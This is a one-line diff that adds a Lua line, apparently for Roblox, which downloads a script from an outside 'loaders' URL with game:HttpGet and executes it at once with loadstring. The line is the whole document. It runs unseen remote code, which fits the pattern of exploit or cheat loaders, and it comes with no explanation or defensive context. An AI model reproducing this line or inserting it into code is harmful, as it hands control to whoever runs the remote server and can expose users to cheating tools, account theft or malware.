@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://eternal-darkness.org/loaders/0ea27be59bf03301b32359471d11d100.lua"))()
